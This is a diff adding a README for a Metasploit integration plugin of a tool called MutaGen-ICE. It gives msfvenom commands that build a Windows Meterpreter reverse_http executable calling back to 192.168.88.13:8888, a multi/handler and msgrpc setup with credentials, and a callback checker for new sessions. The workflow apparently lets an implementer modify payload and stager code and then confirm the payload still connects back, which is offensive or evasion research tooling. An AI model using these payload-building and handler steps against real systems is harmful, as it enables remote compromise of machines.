@@ -1,0 +1,141 @@
+# metasploit
+
+Metasploit Framework integration plugin for MutaGen-ICE, targeting a
+`windows/x64/meterpreter` HTTP payload generated from candidate
+`~/repos/metasploit-framework` source.
+
+## Contents
+
+| File | Purpose |
+| --- | --- |
+| `agent_compile.py` | Regenerates a payload by running the candidate worktree's own `msfvenom` (with that tree's `.ruby-version` Ruby and `BUNDLE_GEMFILE`). |
+| `callback.py` | `metasploit` callback plugin: authenticates to the running msfconsole's `msgrpc` plugin over HTTP MessagePack RPC and polls `session.list` for `functionality_check`. |
+| `msgpack_codec.py` | Standard-library-only MessagePack encoder/decoder for the Metasploit RPC wire format. |
+| `config.json` | Example MutaGen-ICE project config for `~/repos/metasploit-framework`, `windows/x64/meterpreter/reverse_http` on `192.168.88.13:8888`, and `msgrpc` on `127.0.0.1:55552`. |
+| `interfacing.md` | Notes on the `msgrpc` RPC protocol and payload generation. |
+
+## Build tool
+
+```bash
+plugin/metasploit/agent_compile.py \
+  --root /home/dobin/repos/metasploit-framework \
+  --payload windows/x64/meterpreter/reverse_http \
+  --lhost 192.168.88.13 --lport 8888 \
+  --format exe --out tmp/msf_http_8888.exe
+```
+
+Equivalent manual command:
+
+```bash
+cd ~/repos/metasploit-framework
+./msfvenom -p windows/x64/meterpreter/reverse_http \
+  LHOST=192.168.88.13 LPORT=8888 -f exe -o tmp/msf_http_8888.exe
+```
+
+For MutaGen-ICE experiments the build command uses `--root .` from the
+candidate worktree. `agent_compile.py` invokes `ruby <worktree>/msfvenom` with
+`BUNDLE_GEMFILE=<worktree>/Gemfile`, so changes made by the implementer to the
+framework's payload/stager/loader modules (or candidate-local
+`data/meterpreter` overrides) are what gets compiled. It resolves Ruby from
+`--ruby`, `MSF_RUBY`, the tree's `.ruby-version` via rbenv
+(`~/.rbenv/versions/<version>/bin/ruby`), or `PATH`, and prepends that Ruby's
+bin directory to `PATH` for the build.
+
+Useful options (see `--help`):
+
+- `--option KEY=VALUE` — repeatable extra msfvenom datastore option.
+- `-e/--encoder`, `-i/--iterations`, `-b/--bad-chars`, `-a/--arch`,
+  `--platform`, `-s/--space`, `-n/--nops`, `--smallest`, `--template`,
+  `-k/--keep`, `--encrypt`, `--encrypt-key`, `--encrypt-iv`, `--timeout`.
+
+Results are emitted to `--out` (relative paths resolve against the current
+directory; the config uses `tmp/msf_http_8888.exe`, which is already gitignored
+by metasploit-framework). Progress is printed on stderr, the resolved output
+path on stdout.
+
+Note: metasploit-framework contains the framework and payload/stager
+generators. The native Meterpreter agent (`metsrv.dll` and extensions) is
+shipped by the `metasploit-payloads` gem; place candidate-built DLLs in the
+worktree's `data/meterpreter/` (they override the gem at generation time) or
+use a stageless payload if you want the stage embedded directly in the
+generated exe. With a staged payload such as
+`windows/x64/meterpreter/reverse_http`, `msfvenom` emits the first-stage stager
+and the running handler serves the second stage from its own framework's
+`metasploit-payloads` binaries.
+
+## Metasploit setup
+
+The handler and the `msgrpc` plugin must run in the same msfconsole process so
+`session.list` sees the handler's sessions:
+
+```text
+use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_http
+set LHOST 0.0.0.0
+set LPORT 8888
+set ExitOnSession false
+run -j
+load msgrpc User=msf Pass=mutagen ServerHost=127.0.0.1 ServerPort=55552
+```
+
+The config's callback credentials match `load msgrpc User=msf Pass=mutagen ...`.
+If a handler is already running, just run the `load msgrpc ...` line in that
+same console. Verify callback detection from the repo with:
+
+```bash
+python - <<'PY'
+from mutagen_ice.callbacks import create_callback
+from mutagen_ice.config import CallbackConfig
+cb = create_callback(CallbackConfig(type="metasploit", options={
+    "host": "127.0.0.1", "port": 55552, "password": "mutagen",
+}))
+pprint(cb.list_callbacks())
+PY
+```
+
+## Callback plugin
+
+`functionality_check.callback` options:
+
+| Option | Default | Meaning |
+| --- | --- | --- |
+| `type` | — | `metasploit`. |
+| `host` | `127.0.0.1` | RPC host (`MSF_RPC_HOST`). |
+| `port` | `55552` | RPC port; `msgrpc` default is 55552, `msfrpcd` default is 55553 (`MSF_RPC_PORT`). |
+| `endpoint` | `/api/` | RPC HTTP path; alias `uri` (`MSF_RPC_ENDPOINT`). |
+| `username` | `msf` | RPC username; alias `user` (`MSF_RPC_USER`). |
+| `password` | unset | RPC password; alias `pass` (`MSF_RPC_PASS`). |
+| `token` | unset | Optional pre-existing/permanent auth token (`MSF_RPC_TOKEN`). |
+| `ssl` | `false` | Use HTTPS (msgrpc default is plain HTTP) (`MSF_RPC_SSL`). |
+| `verify_tls` | `false` | Verify TLS certificates when `ssl` is enabled. |
+| `request_timeout_s` | `10` | Per-request HTTP timeout (`MSF_RPC_TIMEOUT_S`). |
+| `timeout_s` | `30` | How long to wait for a new session after execution. |
+| `poll_interval_s` | `1` | Polling interval. |
+
+`session.list` is keyed by the framework's monotonically allocated session ID
+(never reused within a server run). The plugin returns each session with `id`
+set to that session ID string, `sid` as an integer, `kind: "session"`, plus the
+safe session summary fields (`type`, `tunnel_local`, `tunnel_peer`,
+`via_exploit`, `via_payload`, `desc`, `info`, `workspace`, `session_host`,
+`session_port`, `target_host`, `username`, `uuid`, `exploit_uuid`, `routes`,
+`arch`, `platform`). No credentials/keys are included.
+
+## Example config
+
+`config.json` uses:
+- source: `/home/dobin/repos/metasploit-framework` (copied to `.mutagen/metasploit/repo`),
+- work tree: `.mutagen/metasploit/`,
+- build: `plugin/metasploit/agent_compile.py --root .` with
+  `windows/x64/meterpreter/reverse_http`, `LHOST=192.168.88.13`, `LPORT=8888`,
+- output: `tmp/msf_http_8888.exe` (ignored by metasploit-framework's `.gitignore`),
+- callback detection: `type: "metasploit"` on `127.0.0.1:55552` (`msgrpc`).
+
+Run with:
+
+```bash
+python -m mutagen_ice.cli init plugin/metasploit/config.json
+python -m mutagen_ice.cli run plugin/metasploit/config.json
+```
+
+See `tests/test_metasploit.py` for unit coverage and `interfacing.md` for the
+RPC protocol details.
